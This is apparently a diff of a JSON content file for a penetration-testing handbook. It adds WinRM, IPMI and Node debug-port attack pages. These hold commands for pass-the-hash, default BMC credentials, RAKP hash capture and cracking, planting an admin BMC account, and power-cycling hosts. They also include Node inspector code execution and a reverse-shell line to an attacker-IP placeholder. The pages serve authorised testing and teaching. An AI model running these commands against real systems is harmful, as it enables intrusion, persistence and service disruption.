+       "outputs": [],
+       "fields": {
+        "lookFor": "a completed transfer and the file appearing at the remote path.",
+        "decision": "upload works → stage the enumeration script or a payload. Download works → pull proof and configs for offline analysis.",
+        "next": "Step 06.",
+        "mistake": "uploading to a path the account cannot write. `C:\\Windows\\Temp` is usually writable; the user's profile is safer.",
+        "evidence": "the local and remote paths, plus a hash or size check."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "winrm-06",
+       "n": "06",
+       "title": "Enumerate from the session",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "whoami /priv\nwhoami /groups\nsysteminfo\nipconfig /all\nnet user <USERNAME> /domain\nnet group \"Domain Admins\" /domain\nqwinsta\nnetstat -ano\ntasklist /svc"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`SeImpersonatePrivilege`, missing patches, a second network adapter, domain group membership, and other logged-on users.",
+        "decision": "`SeImpersonate` → Potato-family escalation. A second subnet → pivot. Domain Admin membership → target the DC.",
+        "next": "the Windows PrivEsc or Tunneling page.",
+        "mistake": "running a full enumeration script before reading `whoami /priv` and `ipconfig`. The first two commands decide the path.",
+        "evidence": "the privilege list, patch level, network adapters, and group membership."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "winrm-07",
+       "n": "07",
+       "title": "Tune SSL, proxy, and logging",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "evil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -S --pub-key <FILE> --priv-key <FILE>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -N\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -U http://<PIVOT_IP>:8080\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -V\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -l <OUTPUT_FILE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a stable session over HTTPS or through a proxy, and a transcript file.",
+        "decision": "SSL handshake fails → `-N` skips peer verification. Direct route blocked → use the proxy or a tunnel.",
+        "next": "Step 06 through the working channel.",
+        "mistake": "disabling certificate verification on a production host without recording it. Note the exception in your evidence.",
+        "evidence": "the connection flags and the transcript path."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "winrm",
+       "tags": [
+        "winrm"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "5985 open",
+         "Validate with `nxc winrm` (Step 02)",
+         "Try every credential interactively"
+        ],
+        [
+         "Valid but access denied",
+         "Check group membership (Step 06)",
+         "Assume the password is wrong"
+        ],
+        [
+         "5986 only",
+         "Evil-WinRM with `-S` (Step 03)",
+         "Send plaintext HTTP"
+        ],
+        [
+         "NT hash only",
+         "Pass-the-hash (Step 04)",
+         "Ask for the plaintext"
+        ],
+        [
+         "Proxy required",
+         "`-U http://proxy` (Step 07)",
+         "Give up on WinRM"
+        ],
+        [
+         "WinRM refused",
+         "SMB or WMI fallback",
+         "Stop with a valid credential"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`Connection refused`",
+         "5985 closed or WinRM disabled",
+         "Use SMB/WMI, or enable the service"
+        ],
+        [
+         "`401 Unauthorized`",
+         "Bad credential or domain",
+         "Try `--local-auth`, check the realm"
+        ],
+        [
+         "`Access denied`",
+         "Account lacks WinRM rights",
+         "Add to Remote Management Users or use another account"
+        ],
+        [
+         "SSL error",
+         "Self-signed certificate",
+         "`-N`, or provide the key pair"
+        ],
+        [
+         "Shell dies on a command",
+         "Output or AMSI issue",
+         "Use `-o`, or run the command through `powershell -c`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The WinRM port and TLS posture.",
+        "The credential or hash that authenticated.",
+        "`whoami`, `hostname`, and the privilege list.",
+        "Files uploaded or downloaded, with paths.",
+        "The transcript file for the session."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`evil-winrm -h`, `nxc winrm -h`.",
+        "Evil-WinRM:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "winrm-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `evil-winrm` and `nxc` help output. No WinRM endpoint was contacted, so every step is **Documented**. Whether an account may use WinRM is environment dependent and decided by group membership, not by the credential alone."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 7
+  },
+  {
+   "slug": "ipmi",
+   "title": "IPMI — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🔧",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 110,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "ipmi"
+   ],
+   "description": "IPMI is a management interface that sits below the operating system. A reachable BMC with a default credential can give you power control, console access, and sometimes a direct path to the host — even when the OS itself is fully patched. It is UDP, so a TCP-only pivot cannot reach it.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "ipmi-detect-ipmi",
+     "title": "Detect IPMI",
+     "rawTitle": "Detect IPMI",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ipmi-01",
+       "n": "01",
+       "title": "Probe the BMC on UDP 623",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sU -p623 --script ipmi-version <TARGET_IP>\nsudo nmap -sU -p623 -sV <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`623/udp open` and an `IPMI version` string in the script output.",
+        "decision": "open and reporting IPMI 2.0 → Step 02. `open|filtered` → resend the query from the pivot; UDP scans are unreliable.",
+        "next": "Step 02.",
+        "mistake": "scanning UDP through a SOCKS proxy. SOCKS carries TCP only; run this from the pivot itself.",
+        "evidence": "the nmap UDP result and the reported BMC version."
        },
        "nextStep": "",
        "notes": "",
@@ -8154,37 +10505,361 @@
      "tables": []
     },
     {
-     "id": "other-services-exposed-debug-ports",
-     "title": "Exposed debug ports",
-     "rawTitle": "G. Exposed debug ports",
+     "id": "ipmi-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
      "blocks": [
       {
        "type": "step",
-       "id": "other-services-12",
-       "n": "12",
-       "title": "Node.js inspector",
-       "priority": "Conditional",
-       "priorityRaw": "Conditional",
+       "id": "ipmi-02",
+       "n": "02",
+       "title": "Test default credentials",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ipmitool -I lanplus -H <TARGET_IP> -U ADMIN -P ADMIN chassis status\nipmitool -I lanplus -H <TARGET_IP> -U root -P calvin chassis status\nipmitool -I lanplus -H <TARGET_IP> -U admin -P password user list"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`ipmitool` is not installed on the audit host (`sudo apt install ipmitool`). The nmap probe needs no extra tooling.",
+        "lookFor": "a chassis status response, or a `user list` showing accounts and privilege levels.",
+        "decision": "a default pair works → Step 03. All rejected → try vendor defaults, or capture the RAKP hash in Step 04.",
+        "next": "Step 03 or Step 04.",
+        "mistake": "using `-I lan` instead of `-I lanplus`. IPMI 2.0 needs `lanplus`; the old `lan` interface fails against most BMCs.",
+        "evidence": "the credential that worked and the account list it returned."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ipmi",
+       "tags": [
+        "ipmi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ipmi-03",
+       "n": "03",
+       "title": "Enumerate the BMC",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user list\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis status\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' fru print\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' sel list\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' lan print 1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a working IPMI credential from Step 02.",
+        "lookFor": "other accounts and their privilege levels, the hardware model, event-log entries, and the BMC network configuration.",
+        "decision": "an administrator-level account exists → Step 05 (add a user or change a password). Read-only access → use `fru` and `sel` for host detail and move on.",
+        "next": "Step 05.",
+        "mistake": "assuming an account with `USER` privilege can do everything. User-level IPMI cannot change power state or accounts.",
+        "evidence": "the user list with privilege levels, plus the FRU and LAN output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ipmi",
+       "tags": [
+        "ipmi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ipmi-04",
+       "n": "04",
+       "title": "Capture a RAKP hash",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfconsole -q -x 'use auxiliary/scanner/ipmi/ipmi_dumphashes; set RHOSTS <TARGET_IP>; run; exit'\nhashcat -m 7300 <HASH_FILE> <WORDLIST>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the BMC answers IPMI 2.0 and you have no working credential. The capture tool is not part of the default install.",
+        "lookFor": "a RAKP response hash for a valid username, then a cracked plaintext.",
+        "decision": "hash captured → crack it and return to Step 02. No hash for any name → the BMC may require IPMI 1.5 or a different transport.",
+        "next": "Step 02 with the recovered credential.",
+        "mistake": "submitting the full RAKP message to hashcat. Extract only the hash fields in the format `-m 7300` expects.",
+        "evidence": "the captured hash (redacted) and the cracked credential."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ipmi",
+       "tags": [
+        "ipmi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ipmi-05",
+       "n": "05",
+       "title": "Create an account or reset one",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user set name 3 oscp\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user set password 3 '<NEW_PASSWORD>'\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user priv 3 4\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' user enable 3\nipmitool -I lanplus -H <TARGET_IP> -U oscp -P '<NEW_PASSWORD>' chassis status"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "an administrator-level IPMI credential. This changes target state; confirm scope first.",
+        "lookFor": "a new account that authenticates at administrator privilege.",
+        "decision": "the account works → you now hold persistent BMC access. Denied → the account you have is not administrator level.",
+        "next": "Step 06.",
+        "mistake": "leaving the new account behind. Remove it at the end of the engagement.",
+        "evidence": "the account id, the commands used, and the successful login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ipmi",
+       "tags": [
+        "ipmi"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ipmi-06",
+       "n": "06",
+       "title": "Power control and console",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis power status\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' chassis power cycle\nipmitool -I lanplus -H <TARGET_IP> -U <USERNAME> -P '<PASSWORD>' sol activate"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "administrator-level IPMI access, and an explicit decision that a reboot is acceptable.",
+        "lookFor": "the current power state, a successful cycle, and a serial console.",
+        "decision": "console access works → you can watch boot and interact with the loader. A power cycle is destructive → get approval before running it.",
+        "next": "proof capture, then restore power state.",
+        "mistake": "power-cycling a production host. This is the most destructive action on the page; it needs explicit authorisation.",
+        "evidence": "the power status before and after, and the console transcript."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ipmi",
+       "tags": [
+        "ipmi"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "623/udp open",
+         "Test defaults (Step 02)",
+         "Scan UDP through SOCKS"
+        ],
+        [
+         "Default credential works",
+         "Enumerate users (Step 03)",
+         "Stop at `chassis status`"
+        ],
+        [
+         "No credential",
+         "Capture a RAKP hash (Step 04)",
+         "Brute-force the BMC login blindly"
+        ],
+        [
+         "Admin access",
+         "Add an account (Step 05)",
+         "Leave it behind afterwards"
+        ],
+        [
+         "Console needed",
+         "`sol activate` (Step 06)",
+         "Power-cycle without approval"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`Unable to establish IPMI v2 / RMCP+ session`",
+         "Wrong interface or cipher",
+         "Use `-I lanplus`; add `-C 3` for older BMCs"
+        ],
+        [
+         "`RAKP 2 message indicates an error`",
+         "Wrong password",
+         "Confirm the account and privilege level"
+        ],
+        [
+         "`Activate failed: Invalid Session ID`",
+         "Stale session",
+         "Reconnect; the BMC limits concurrent sessions"
+        ],
+        [
+         "UDP scan finds nothing",
+         "Filtered or wrong subnet",
+         "Probe from the pivot on the same segment"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The BMC version and the open UDP port.",
+        "The account and privilege level that authenticated.",
+        "The FRU/hardware detail and the LAN configuration.",
+        "For the hash path: the captured hash (redacted) and the cracked credential.",
+        "Any change to accounts or power state, with the restore action."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man ipmitool`.",
+        "HackTricks, IPMI pentesting:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ipmi-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and from the previous `other-services` page. `ipmitool` is not installed on the audit host, so every `ipmitool` step is **Documented** and marked as environment dependent. No BMC was contacted. All state-changing steps are **Advanced** and must only run on an authorised lab target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 6
+  },
+  {
+   "slug": "debug-ports",
+   "title": "Debug Ports — Node Inspector & Friends",
+   "navTitle": "",
+   "icon": "🐛",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 120,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "debug-ports"
+   ],
+   "description": "a debug port is an open door that the developer left for themselves. When a process starts with `--inspect`, `--debug`, or a similar flag, it usually accepts commands from anyone who can reach the port. These are not a protocol you scan for by name — you find them in a process list, a `netstat` output, or a container config, then talk to them directly.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "debug-ports-detect-a-debug-port",
+     "title": "Detect a debug port",
+     "rawTitle": "Detect a debug port",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "debug-ports-01",
+       "n": "01",
+       "title": "Find the process and the port",
+       "priority": "Core",
+       "priorityRaw": "Core",
        "runOn": "target",
        "status": "Documented",
        "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "# from a process list, spot an inspector port\nps aux | grep -- --inspect\n# attach a debugger from the target\nnode inspect 127.0.0.1:9229"
-        },
-        {
-         "lang": "text",
-         "code": "# in the debugger REPL, execute in the target's context\nexec('process.getuid()')\nexec('require(\"child_process\").execSync(\"id\").toString()')"
+         "code": "ps aux | grep -- --inspect\nps aux | grep -- --debug\nss -tulpn\nnetstat -ano"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`Debugger attached` and the command output from the **target** process.",
-        "decision": "the inspector listens on `127.0.0.1` only → you need local access or a tunnel (Tunneling & Pivoting). Bound to `0.0.0.0` → reachable directly.",
-        "next": "use the code execution to read flags or escalate.",
-        "mistake": "connecting to the HTTP port with a browser. The inspector protocol is WebSocket; use `node inspect` or the Chrome DevTools `devtools://` endpoint.",
-        "evidence": "the command output and the process command line that exposed the port."
+        "lookFor": "a process started with `--inspect`, `--inspect-brk`, `--debug`, or `--debug-brk`, and the port it bound to (9229 is the Node default).",
+        "decision": "bound to `0.0.0.0` or the target's own address → reachable in Step 02. Bound to `127.0.0.1` → you need local access or a tunnel.",
+        "next": "Step 02.",
+        "mistake": "reading only `ps aux` without the full command line. The flag is often at the end of a long `node` invocation.",
+        "evidence": "the process command line and the listening socket."
        },
        "nextStep": "",
        "notes": "",
@@ -8198,62 +10873,164 @@
      "tables": []
     },
     {
-     "id": "other-services-decision-tree",
+     "id": "debug-ports-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "debug-ports-02",
+       "n": "02",
+       "title": "Reach the inspector endpoint",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS http://<TARGET_IP>:9229/json\ncurl -sS http://<TARGET_IP>:9229/json/list\nnode inspect <TARGET_IP>:9229"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a JSON array with a `webSocketDebuggerUrl`, or `Debugger attached` from the CLI.",
+        "decision": "the JSON responds → Step 03. Connection refused but the port is open → the inspector may speak only WebSocket; use the Node CLI or a DevTools tunnel.",
+        "next": "Step 03.",
+        "mistake": "loading the port in a browser. The inspector protocol is WebSocket, not plain HTTP; the browser shows only the JSON metadata.",
+        "evidence": "the JSON metadata (with the URL) and the attached-debugger message."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "node",
+       "tags": [
+        "node"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "debug-ports-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "debug-ports-03",
+       "n": "03",
+       "title": "Execute in the target's context",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "exec('process.getuid()')\nexec('require(\"child_process\").execSync(\"id\").toString()')\nexec('require(\"child_process\").execSync(\"cat /etc/passwd\").toString()')"
+        },
+        {
+         "lang": "bash",
+         "code": "node inspect <TARGET_IP>:9229"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the inspector is reachable and `node inspect` has attached.",
+        "lookFor": "the return value of each expression — the UID, the `id` output, or file contents.",
+        "decision": "execution works → the process's own privileges are your privileges. Drop to a shell in Step 04.",
+        "next": "Step 04.",
+        "mistake": "assuming the inspector runs as root. It runs as the process owner; check `process.getuid()` before planning escalation.",
+        "evidence": "the expression and its output, plus the process owner."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "node",
+       "tags": [
+        "node"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "debug-ports-04",
+       "n": "04",
+       "title": "Turn the inspector into a shell",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "exec('require(\"child_process\").execSync(\"bash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\")')"
+        },
+        {
+         "lang": "bash",
+         "code": "nc -lvnp <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "code execution through the inspector from Step 03.",
+        "lookFor": "a callback on the listener with the target's hostname and `id`.",
+        "decision": "shell arrives → capture proof and enumerate locally. No callback → outbound egress is filtered; read files through `exec` instead.",
+        "next": "the Linux PrivEsc page.",
+        "mistake": "sending a Bash payload to a process that is not Bash. Confirm the OS and shell first, or read the flag through `exec` and skip the shell.",
+        "evidence": "the callback, `id`, `hostname`, and the process command line that exposed the port."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "node",
+       "tags": [
+        "node"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "debug-ports-decision-tree",
      "title": "Decision tree",
-     "rawTitle": "H. Decision tree",
+     "rawTitle": "Decision tree",
      "blocks": [
       {
        "type": "table",
        "headers": [
         "Finding",
         "Do this",
-        "Do **not**"
+        "Do not"
        ],
        "rows": [
         [
-         "2049 open",
-         "`showmount -e` (Step 01)",
-         "Assume it needs credentials"
+         "`--inspect` in a process list",
+         "Check the bind address (Step 01)",
+         "Assume it is local-only"
         ],
         [
-         "SMTP 25",
-         "VRFY/RCPT probe (Steps 03-04)",
-         "Brute force passwords first"
+         "Bound to `127.0.0.1`",
+         "Tunnel or get local access",
+         "Try to connect directly"
         ],
         [
-         "161/udp answers",
-         "Walk + targeted OIDs (Steps 05-06)",
-         "Ignore process lists"
+         "`/json` responds",
+         "Attach with `node inspect` (Step 02)",
+         "Use a browser as the client"
         ],
         [
-         "3306",
-         "Try root/no password (Step 07)",
-         "Assume it is firewalled"
+         "Execution works",
+         "Read files or spawn a shell (Steps 03-04)",
+         "Assume root"
         ],
         [
-         "1433",
-         "`mssqlclient -windows-auth` (Step 08)",
-         "Use SQL auth on a domain instance"
-        ],
-        [
-         "3389",
-         "xfreerdp (Step 09)",
-         "Conclude a credential is bad from one RDP error"
-        ],
-        [
-         "5985",
-         "evil-winrm (Step 10)",
-         "Use psexec on a WinRM-only host"
-        ],
-        [
-         "623/udp",
-         "nmap ipmi-version (Step 11)",
-         "Proxy a UDP scan"
-        ],
-        [
-         "`--inspect` in ps",
-         "Attach and `exec` (Step 12)",
-         "Treat it as a normal HTTP port"
+         "No egress",
+         "Read data through `exec`",
+         "Fight a filtered reverse shell"
         ]
        ]
       }
@@ -8261,9 +11038,9 @@
      "tables": []
     },
     {
-     "id": "other-services-troubleshooting",
+     "id": "debug-ports-troubleshooting",
      "title": "Troubleshooting",
-     "rawTitle": "I. Troubleshooting",
+     "rawTitle": "Troubleshooting",
      "blocks": [
       {
        "type": "table",
@@ -8274,111 +11051,77 @@
        ],
        "rows": [
         [
-         "`showmount: RPC: Port mapper failure`",
-         "111/2049 filtered",
-         "Try from the pivot"
+         "`Connection refused`",
+         "Bound to loopback only",
+         "Tunnel to the port or run locally"
         ],
         [
-         "NFS mount hangs",
-         "Version mismatch",
-         "`-o vers=3,nolock`"
+         "`WebSocket connection failed`",
+         "Wrong client or URL",
+         "Use `node inspect` or the `ws://` URL from `/json`"
         ],
         [
-         "SMTP VRFY `252`",
-         "Server refuses to confirm",
-         "Use RCPT with a domain"
+         "`exec` returns undefined",
+         "Async context",
+         "Use `execSync(...).toString()`"
         ],
         [
-         "SNMP `Timeout`",
-         "Wrong community / ACL",
-         "`onesixtyone`, try from pivot"
-        ],
-        [
-         "MySQL `Access denied`",
-         "Wrong host grant",
-         "Try `root@localhost` from the target"
-        ],
-        [
-         "MSSQL TLS error",
-         "Old encryption",
-         "Add `-ssl`/`-port 1433` variants; check the instance port"
-        ],
-        [
-         "RDP `credSSP` error",
-         "NLA",
-         "`/cert:ignore`, or update FreeRDP"
-        ],
-        [
-         "WinRM 5985 refused",
-         "Service disabled",
-         "Use SMB/WMI instead"
+         "Inspector closes immediately",
+         "`--inspect-brk` waits for a breakpoint",
+         "Resume or attach a DevTools client"
         ]
        ]
-      },
-      {
-       "type": "p",
-       "text": "**Pivoting variant.** Most of these are TCP and work through proxychains:"
-      },
-      {
-       "type": "code",
-       "lang": "bash",
-       "code": "proxychains4 mysql -h <TARGET_IP> -u <USERNAME> -p\nproxychains4 xfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:<PASSWORD> /cert:ignore\nproxychains4 evil-winrm -i <TARGET_IP> -u <USERNAME> -p <PASSWORD>"
-      },
-      {
-       "type": "p",
-       "text": "SNMP (161/udp) and IPMI (623/udp) are **UDP** and will not traverse a SOCKS proxy — run those from the pivot host itself. RDP over a proxy is slow; expect a laggy desktop."
       }
      ],
      "tables": []
     },
     {
-     "id": "other-services-evidence-to-preserve",
-     "title": "Evidence to preserve",
-     "rawTitle": "J. Evidence to preserve",
+     "id": "debug-ports-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
      "blocks": [
       {
        "type": "ul",
        "items": [
-        "The service version and the exact command that produced a lead.",
-        "Credentials recovered from configs, SNMP strings, or database rows.",
-        "For GUI access: a screenshot showing the desktop and host identity.",
-        "For NFS: the export options, especially `no_root_squash`."
+        "The process command line showing the debug flag and the port.",
+        "The `/json` metadata proving the inspector is open.",
+        "The executed expressions and their output.",
+        "The shell callback and `id`, if one was obtained."
        ]
       }
      ],
      "tables": []
     },
     {
-     "id": "other-services-references",
+     "id": "debug-ports-references",
      "title": "References",
-     "rawTitle": "L. References",
+     "rawTitle": "References",
      "blocks": [
       {
        "type": "ul",
        "items": [
-        "HackTricks network services: [https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-network.html](https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-network.html)",
-        "Impacket mssqlclient: [https://github.com/fortra/impacket](https://github.com/fortra/impacket)",
-        "evil-winrm: [https://github.com/Hackplayers/evil-winrm](https://github.com/Hackplayers/evil-winrm)"
+        "Node.js inspector:",
+        "`node inspect --help`."
        ]
       }
      ],
      "tables": []
     },
     {
-     "id": "other-services-verification-note",
+     "id": "debug-ports-verification-note",
      "title": "Verification note",
-     "rawTitle": "M. Verification note",
+     "rawTitle": "Verification note",
      "blocks": [
       {
        "type": "p",
-       "text": "`showmount`, `mount.nfs`, `smtp-user-enum`, `nc`, `snmpwalk`, `onesixtyone`, `mysql`, `impacket-mssqlclient`, `xfreerdp`, `evil-winrm` and `nmap` are installed here; their flags were checked against local help or the documented interface, so those steps are **Syntax Checked**. `ipmitool` is **not installed**, so Step 11's follow-up is **Documented**. The Node.js inspector technique is reconstructed from the old stub and was not executed — also **Documented**. Nothing was run against a live target, so no step is **Lab Tested**."
+       "text": "The Node.js inspector technique is carried over from the previous `other-services` page and reworded. `node` is installed on the audit host but no inspector was contacted, so every step is **Documented**. Remote bind addresses are environment dependent, and the shell step needs outbound egress."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 12,
-   "commandCount": 15
+   "stepCount": 4,
+   "commandCount": 6
   },
   {
    "id": "4011e51238b581649211c0c5db9c94f8",
@@ -23523,7 +26266,7 @@
         [
          "Syntax Checked",
          "Flags and quoting checked against the tool installed on the build host; no target was contacted.",
-         "282"
+         "271"
         ],
         [
          "Environment Dependent",
@@ -23533,7 +26276,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "167"
+         "228"
         ]
        ]
       },
@@ -23561,13 +26304,22 @@
        ],
        "rows": [
         [
+         "**braa**",
+         "`braa`",
+         "braa; `sudo apt install braa`",
+         "Kali / Linux",
+         "user",
+         "Fast SNMP subtree walker; one community string per target.",
+         "SNMP"
+        ],
+        [
          "**dig**",
          "`dig`",
